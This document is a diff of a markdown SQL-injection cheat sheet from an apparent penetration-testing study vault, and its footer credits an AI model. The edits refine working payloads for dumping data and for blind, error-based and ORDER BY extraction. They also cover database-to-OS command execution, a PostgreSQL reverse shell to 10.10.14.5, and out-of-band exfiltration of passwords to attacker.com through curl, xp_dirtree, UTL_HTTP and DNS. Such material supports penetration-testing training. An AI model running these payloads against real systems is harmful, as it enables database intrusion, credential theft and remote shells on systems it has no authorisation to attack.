@@ -6,7 +6,7 @@
 
 SQL injection occurs when unsanitized user input is inserted directly into a SQL query, allowing an attacker to modify query logic, dump data, write files, or execute OS commands.
 
-**Injection points:** GET/POST parameters, cookies, HTTP headers (X-Forwarded-For, User-Agent, Referer), JSON/XML body fields. Pairs with [[NoSQL Injection]], [[Web Attacks]], [[File Inclusion]].
+**Injection points:** GET/POST parameters, cookies, HTTP headers (X-Forwarded-For, User-Agent, Referer), JSON/XML body fields. Pairs with [[Techniques/NoSQL Injection|NoSQL Injection]], [[Class notes/HTB Academy/CPTS v2 (claude)/Web Attacks|Web Attacks]], [[Class notes/HTB Academy/CPTS v2 (claude)/File Inclusion|File Inclusion]].
 
 **Categories:**
 
@@ -54,7 +54,7 @@ SQL injection occurs when unsanitized user input is inserted directly into a SQL
 | MySQL | `-- -` &nbsp;&nbsp; `#` &nbsp;&nbsp; `/**/` |
 | MSSQL | `--` &nbsp;&nbsp; `/**/` |
 | PostgreSQL | `--` &nbsp;&nbsp; `/**/` |
-| Oracle | `--` |
+| Oracle | `--` &nbsp;&nbsp; `/**/` |
 | SQLite | `--` &nbsp;&nbsp; `/**/` |
 
 > [!note] **SQLite dialect + RCE differ enough to warrant their own note.** No `#` comment, `||` for concat, `sqlite_master` instead of `information_schema`, no file-read primitive, and RCE via `ATTACH DATABASE` (webshell write) rather than `INTO OUTFILE`/`COPY … PROGRAM`. Full breakdown: [[Services/Database Services/SQLite|SQLite]].
@@ -142,7 +142,7 @@ Replace NULLs with strings to find which columns are reflected in the response:
 ' UNION SELECT NULL,(SELECT LISTAGG(username||':'||password, chr(10)) WITHIN GROUP (ORDER BY username) FROM users),NULL FROM dual-- -
 ```
 
-> [!tip] `GROUP_CONCAT` output is truncated at `group_concat_max_len` (default **1024 bytes**) — if the dump looks cut off, either raise it (`SET SESSION group_concat_max_len=1000000` where you have a stacked-query/privilege) or page with `LIMIT`/`OFFSET`.
+> [!tip] `GROUP_CONCAT` output is truncated at `group_concat_max_len`: default **1024 bytes on MySQL**, **1048576 on MariaDB** (lab-checked 11.8) — if the dump looks cut off, either raise it (`SET SESSION group_concat_max_len=1000000` where you have a stacked-query/privilege) or page with `LIMIT`/`OFFSET`.
 
 ---
 
@@ -240,7 +240,8 @@ Landing as a **DBA / superuser** is the whole game: it unlocks direct OS command
 
 ```sql
 -- MySQL — DBA ≈ FILE priv + writable plugin dir (needed for UDF)
-' UNION SELECT NULL,super_priv,NULL FROM mysql.user WHERE user=CURRENT_USER()-- -   -- 'Y' = SUPER
+' UNION SELECT NULL,super_priv,NULL FROM mysql.user WHERE user=SUBSTRING_INDEX(CURRENT_USER(),'@',1)-- -   -- 'Y' = SUPER
+-- (CURRENT_USER() returns 'user@host', so a bare user=CURRENT_USER() matches 0 rows; lab-checked)
 ' UNION SELECT NULL,@@secure_file_priv,NULL-- -                                    -- '' (empty) = can write anywhere
 -- MSSQL — 1 = sysadmin (full)
 '; SELECT IS_SRVROLEMEMBER('sysadmin')-- -
@@ -278,7 +279,9 @@ Landing as a **DBA / superuser** is the whole game: it unlocks direct OS command
 
 The webshell above needs a writable, web-served directory. As **DBA** you can instead get **direct OS command execution** by loading the `lib_mysqludf_sys` shared library into the plugin dir and registering its functions — no web server required. This is the real MySQL "turn it on" RCE, and it's exactly what `sqlmap --os-shell` automates for MySQL.
 
-**Preconditions:** `FILE` priv + `@@secure_file_priv` empty (write anywhere) + you can write to `@@plugin_dir`. Stacked queries (or a stacked-capable sink) make this far easier.
+**Preconditions:** `FILE` priv + `@@secure_file_priv` empty (write anywhere) + **the `mysqld` OS user can write to `@@plugin_dir`**. Stacked queries (or a stacked-capable sink) make this far easier.
+
+> [!warning] On distro packages the plugin dir is usually **`root:root 755`** (Kali/Debian `/usr/lib/mysql/plugin`, lab-checked), so even a DBA's `INTO DUMPFILE` there fails with errno 13. The UDF path is realistic on Windows installs, hand-built/containerised servers, or where `plugin_dir` was pointed somewhere writable. Check before spending time on it.
 
 ```sql
 SELECT @@plugin_dir;                 -- where the .so/.dll must land, e.g. /usr/lib/mysql/plugin/
@@ -331,7 +334,8 @@ SELECT value FROM sys.configurations WHERE name='xp_cmdshell'
 '; EXECUTE AS LOGIN='sa'; SELECT IS_SRVROLEMEMBER('sysadmin')-- -
 -- db_owner on a TRUSTWORTHY database owned by a sysadmin → escalate to sysadmin:
 '; EXECUTE AS USER='dbo'; EXEC sp_addsrvrolemember 'yourlogin','sysadmin'-- -
--- Linked server with rpcout enabled often runs as sa on the remote instance:
+-- Linked server with rpcout enabled runs as the login it's mapped to on the remote instance
+-- (check: SELECT * FROM sys.linked_logins) — often over-privileged, sometimes sa:
 '; EXEC('EXEC sp_configure ''xp_cmdshell'',1; RECONFIGURE') AT [LINKEDSRV]-- -
 ```
 
@@ -346,7 +350,7 @@ COPY cmd_output FROM PROGRAM 'id';
 SELECT * FROM cmd_output;
 
 -- Reverse shell needs no table (COPY ... TO PROGRAM)
-'; COPY (SELECT '') TO PROGRAM 'bash -c "bash -i >& /dev/tcp/10.10.14.5/4444 0>&1"'-- -
+'; COPY (SELECT '') TO PROGRAM 'bash -c "bash -i >& /dev/tcp/10.10.14.5/9001 0>&1"'-- -
 ```
 
 > [!note]
@@ -374,6 +378,11 @@ Identify true vs false response difference, then extract data character by chara
 
 -- Extract password hash character by character
 ' AND SUBSTRING((SELECT password FROM users LIMIT 1),1,1)='a'-- -
+
+-- Case matters for hashes/tokens: MySQL's default collation is case-INSENSITIVE ('a'='A' is true).
+-- Compare bytes instead (lab-checked: 'a'='A' → 1, BINARY 'a'='A' → 0)
+' AND BINARY SUBSTRING((SELECT password FROM users LIMIT 1),1,1)='a'-- -
+' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))=97-- -     -- also enables binary search with > / <
 ```
 
 ### Time-Based Blind
@@ -394,8 +403,12 @@ No visible response difference — use delays to infer:
 '; SELECT pg_sleep(5)-- -
 '; SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END-- -
 
--- Oracle
-' OR 1=1 AND DBMS_LOCK.SLEEP(5)-- -
+-- PostgreSQL without stacking (works inside a WHERE; lab-checked 2 s delay)
+' AND 1=(SELECT 1 FROM pg_sleep(5))-- -
+
+-- Oracle — DBMS_LOCK.SLEEP is a *procedure* (not usable in an expression, needs an EXECUTE grant);
+-- RECEIVE_MESSAGE is a function that waits for the timeout, then returns 1
+' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5)-- -
 ```
 
 ---
@@ -414,6 +427,11 @@ Force DB to return data inside error messages:
 
 -- MSSQL (CONVERT/CAST)
 ' AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))-- -
+
+-- PostgreSQL (CAST) — the error echoes the whole value, no length cap
+' AND 1=CAST((SELECT password FROM users WHERE username='admin') AS int)-- -
+-- → ERROR: invalid input syntax for type integer: "s3cr3tHash"   (lab-checked, PG 18)
+-- many rows at once: CAST((SELECT string_agg(username||':'||password,',') FROM users) AS int)
 ```
 
 > [!warning] **`extractvalue`/`updatexml` truncate output to ~31 characters.** The XPATH error only echoes the first ~31 chars of your string, so a 32-hex MD5 or a 60-char bcrypt comes back **chopped**. Page long values with `SUBSTRING` and stitch them:
@@ -440,7 +458,8 @@ Used when there's no visible response and time-based is unreliable. Exfil data v
 
 -- MSSQL — xp_dirtree forces SMB/DNS callback
 '; EXEC master..xp_dirtree '\\attacker.com\test'-- -
-'; EXEC master..xp_dirtree CONCAT('\\\\', (SELECT TOP 1 password FROM users), '.attacker.com\\x')-- -
+-- EXEC arguments must be constants or variables, not expressions → build the path in a variable
+'; DECLARE @p VARCHAR(1024); SELECT @p='\\'+(SELECT TOP 1 password FROM users)+'.attacker.com\x'; EXEC master..xp_dirtree @p-- -
 
 -- MSSQL — xp_fileexist alternative
 '; EXEC xp_fileexist '\\attacker.com\test'-- -
@@ -449,7 +468,7 @@ Used when there's no visible response and time-based is unreliable. Exfil data v
 '; COPY (SELECT password FROM users LIMIT 1) TO PROGRAM 'curl http://attacker.com/?d=$(cat)'-- -
 
 -- Oracle — UTL_HTTP (see Oracle section)
--- Oracle — UTL_DNS_RESOLVE
+-- Oracle — DNS lookup via UTL_INADDR (11g+ needs a network ACL for the DB user)
 ' UNION SELECT UTL_INADDR.GET_HOST_ADDRESS((SELECT password FROM users WHERE rownum=1)||'.attacker.com'),NULL FROM dual-- -
 ```
 
@@ -465,12 +484,12 @@ Used when there's no visible response and time-based is unreliable. Exfil data v
 | **Version** | `@@version` | `@@VERSION` | `version()` | `SELECT banner FROM v$version` |
 | **Current user** | `user()` | `SYSTEM_USER` | `current_user` | `USER` |
 | **Current DB** | `database()` | `DB_NAME()` | `current_database()` | `SYS_CONTEXT('USERENV','DB_NAME') FROM dual` |
-| **List DBs** | `information_schema.schemata` | `sys.databases` | `pg_database` | `v$database` |
+| **List DBs** | `information_schema.schemata` | `sys.databases` | `pg_database` | `ALL_USERS` (schemas; `v$database` is the one instance) |
 | **List tables** | `information_schema.tables` | `information_schema.tables` | `information_schema.tables` | `ALL_TABLES` |
 | **List columns** | `information_schema.columns` | `information_schema.columns` | `information_schema.columns` | `ALL_TAB_COLUMNS` |
-| **Sleep** | `SLEEP(5)` | `WAITFOR DELAY '0:0:5'` | `pg_sleep(5)` | `DBMS_LOCK.SLEEP(5)` |
+| **Sleep** | `SLEEP(5)` | `WAITFOR DELAY '0:0:5'` | `pg_sleep(5)` | `DBMS_PIPE.RECEIVE_MESSAGE('a',5)` |
 | **String concat** | `concat(a,0x3a,b)` | `a+b` | `a\|\|b` | `a\|\|b` |
-| **File read** | `LOAD_FILE('/etc/passwd')` | `BULK INSERT` / `OPENROWSET` | `COPY TO` | `UTL_FILE` |
+| **File read** | `LOAD_FILE('/etc/passwd')` | `BULK INSERT` / `OPENROWSET` | `pg_read_file('/etc/passwd')` / `COPY t FROM '/etc/passwd'` | `UTL_FILE` (PL/SQL only) |
 | **RCE** | UDF `sys_exec` (DBA) / `INTO OUTFILE` webshell | `xp_cmdshell` / `sp_OACreate` OLE | `COPY … FROM PROGRAM` | `DBMS_SCHEDULER` / Java |
 
 ---
@@ -501,9 +520,9 @@ Referer: ' AND 1=2-- -
 **sqlmap — test specific header:**
 
 ```bash
-# Inject into User-Agent
+# Header testing by level (sqlmap source): Cookie at --level=2, User-Agent + Referer at 3, Host at 5.
+# Other headers (X-Forwarded-For, custom ones) are never tested automatically → mark them with *
 sqlmap -u "http://target.com/" --level=3 --batch
-# level=3+ enables header injection testing automatically
 
 # Manually specify header injection point with *
 sqlmap -u "http://target.com/" -H "User-Agent: *" --batch
@@ -530,7 +549,7 @@ Content-Type: application/json
 ```
 
 ```bash
-# Escape the quote for JSON validity — \" in the body, ' in the SQL
+# A ' needs no JSON escaping; the '"'"' below is just how a ' gets inside a single-quoted shell string
 curl -s -X POST https://target.com/api/search \
   -H 'Content-Type: application/json' \
   -d '{"filter":"x'"'"' OR 1=1-- -","limit":10}'
@@ -547,11 +566,37 @@ Injectable spots people miss in APIs:
 |---|---|
 | Nested object values | `{"user":{"id":"1' OR 1=1-- -"}}` — flattened into a query server-side |
 | Array elements | `{"ids":["1","2' UNION..."]}` — often joined into an `IN (…)` clause |
-| Sort / order fields | `{"sort":"name; DROP…"}` — **identifiers can't be parameterised**, so these are frequently concatenated |
+| Sort / order fields | `{"sort":"name"}` → `ORDER BY name` — **identifiers can't be parameterised**, so these are frequently concatenated (payloads below) |
 | `limit` / `offset` | Numeric context, no quotes needed to break out |
 
 > [!tip]
 > `ORDER BY` and column/table names are the highest-yield API targets. Prepared statements cannot parameterise an identifier, so even a codebase that uses them everywhere else usually string-builds the sort clause.
+
+---
+
+## ORDER BY / Sort-Parameter Injection
+
+The highest-yield spot in "we use prepared statements" apps (identifiers can't be bound), but it needs its own payloads: **you're inside `ORDER BY`, so `UNION` is impossible** (`… ORDER BY id UNION SELECT 9` → syntax error) and quotes are often absent. Confirm it's injectable with `?sort=id` vs `?sort=price` vs `?sort=(SELECT 1)`, then extract with one of these. Every payload below was lab-checked on MariaDB 11.8 / PostgreSQL 18.
+
+```sql
+-- 1. Boolean via row order (MySQL + PostgreSQL): true → sorted by id, false → by price
+?sort=(CASE WHEN (SELECT SUBSTRING(password,1,1) FROM users WHERE username='admin')='s' THEN id ELSE price END)
+--   lab: true → 1 2 3, false → 2 3 1. Diff the row order, not the page length
+
+-- 2. Error oracle (MySQL): a 2-row subquery errors ONLY when the condition is true
+?sort=IF((SELECT SUBSTRING(password,1,1) FROM users WHERE username='admin')='s',(SELECT 1 UNION SELECT 2),1)
+--   true → "Subquery returns more than 1 row" (HTTP 500); false → normal page
+
+-- 3. Error-based value leak (PostgreSQL): the whole value in one request
+?sort=CAST((SELECT password FROM users WHERE username='admin') AS int)
+--   → invalid input syntax for type integer: "s3cr3tHash"
+
+-- 4. Time-based (MySQL): wrap SLEEP in a derived table, or it runs ONCE PER ROW
+?sort=(SELECT 1 FROM (SELECT SLEEP(5))x)                  -- sleeps once (lab: 1 s for SLEEP(1))
+?sort=IF(1=1,SLEEP(5),1)                                  -- sleeps rows × 5 s (lab: 3 rows → 3 s for SLEEP(1))
+```
+
+> [!tip] **sqlmap** handles this context too. Give it the sort parameter, and if detection is weak add `--technique=BT --level=3`; `--prefix`/`--suffix` usually aren't needed because no quote is open. A direction parameter (`?dir=asc`) is often concatenated as well: try `?dir=asc,(SELECT 1 FROM (SELECT SLEEP(5))x)`.
 
 ---
 
@@ -676,15 +721,19 @@ Oracle differs significantly — all `SELECT` statements require a `FROM` clause
 **Blind time-based:**
 
 ```sql
-' AND 1=1 AND DBMS_LOCK.SLEEP(5)-- -
-' OR 1=1 AND DBMS_PIPE.RECEIVE_MESSAGE('x',5)=1-- -
+' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('x',5)-- -
+-- (DBMS_LOCK.SLEEP / DBMS_SESSION.SLEEP are procedures: they can't sit in a WHERE expression)
 ```
 
 **Error-based:**
 
 ```sql
-' AND 1=CAST((SELECT user FROM dual) AS int)-- -
-' AND TO_NUMBER((SELECT user FROM dual))=1-- -
+-- Note: CAST/TO_NUMBER of a string raises ORA-01722 "invalid number" WITHOUT echoing the value,
+-- so unlike MSSQL/PostgreSQL that leaks nothing. Use one of these instead:
+-- Conditional error (boolean oracle): divide-by-zero only when the condition is true
+' AND 1=(SELECT CASE WHEN (SUBSTR(user,1,1)='S') THEN TO_NUMBER(1/0) ELSE 1 END FROM dual)-- -
+-- Value in the error text (needs Oracle Text / CTXSYS; not lab-tested here)
+' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT user FROM dual))-- -
 ```
 
 **Privileges:**
@@ -694,17 +743,13 @@ Oracle differs significantly — all `SELECT` statements require a `FROM` clause
 ' UNION SELECT granted_role,NULL FROM session_roles-- -
 ```
 
-**File access (UTL_FILE — requires directory object):**
-
-```sql
--- Check if UTL_FILE accessible (error-based discovery)
-' AND UTL_FILE.FOPEN('DIRECTORY','file.txt','R') IS NOT NULL-- -
-```
+**File access:** `UTL_FILE` needs a PL/SQL block and a `DIRECTORY` object you can read; its `FOPEN` returns a PL/SQL record, so it can't be called from a plain `SELECT` injection. From SQLi, file read on Oracle is realistic only with a stacked PL/SQL sink or an existing helper function.
 
 **OOB via UTL_HTTP:**
 
 ```sql
 ' UNION SELECT UTL_HTTP.REQUEST('http://<AttackerIP>/'||user),NULL FROM dual-- -
+-- 11g+: needs a network ACL granting the DB user connect (default: denied) → ORA-24247 if not
 ```
 
 ---
@@ -718,8 +763,11 @@ SeLeCt UsEr()
 
 ### Inline comments
 ```sql
-SE/**/LECT user/**/()
-' UN/**/ION SE/**/LECT NULL-- -
+-- /**/ replaces the SPACES between tokens; it can't split a keyword
+' UNION/**/SELECT/**/NULL-- -
+-- SE/**/LECT fails: the comment becomes a space → "near 'SE LECT'" (lab-checked)
+-- MySQL/MariaDB versioned comments hide a whole keyword from naive filters (lab-checked):
+' /*!50000UNION*/ /*!50000SELECT*/ NULL-- -
 ```
 
 ### URL encoding
@@ -946,7 +994,7 @@ What you're up against, and where each control still leaks — useful for the re
 
 7. Don't forget non-param injection points
    - HTTP headers: User-Agent, X-Forwarded-For, Referer
-   - sqlmap --level=3+ to auto-test headers
+   - sqlmap --level=3 tests UA/Referer (5 adds Host); mark others with -H "X-Forwarded-For: *"
    - JSON body fields
 
 8. If input is stored (registration, profile, etc.)
@@ -954,7 +1002,7 @@ What you're up against, and where each control still leaks — useful for the re
    - sqlmap --second-url for automated testing
 
 9. If MSSQL or PostgreSQL — try stacked queries
-   - '; SELECT SLEEP(5)-- - to confirm
+   - MSSQL '; WAITFOR DELAY '0:0:5'-- -  ·  PostgreSQL '; SELECT pg_sleep(5)-- -  to confirm
    - Chain xp_cmdshell enable + exec in one payload
 
 10. Automate with sqlmap
@@ -964,12 +1012,12 @@ What you're up against, and where each control still leaks — useful for the re
     - Add tamper scripts if WAF present
 ```
 
-> For NoSQL injection (MongoDB, Redis, CouchDB) see [[NoSQL Injection]]
+> For NoSQL injection (MongoDB, Redis, CouchDB) see [[Techniques/NoSQL Injection|NoSQL Injection]]
 
 > [!note] **See also** — the service-side attack notes for the databases behind these injections: [[Services/Database Services/MySQL|MySQL]] (`INTO OUTFILE`, UDF RCE), [[Services/Database Services/MSSQL|MSSQL]] (`xp_cmdshell`, linked servers), [[Services/Database Services/PostgreSQL|PostgreSQL]] (`COPY … TO/FROM PROGRAM`, `lo_export` webshell) and [[Services/Database Services/SQLite|SQLite]] (dialect quirks, `ATTACH`/`writefile` webshell).
 
 ---
 
 *Created: 2026-02-27*
-*Updated: 2026-09-22*
-*Model: claude-opus-4-8*
+*Updated: 2026-12-18*
+*Model: claude-opus-5-5*
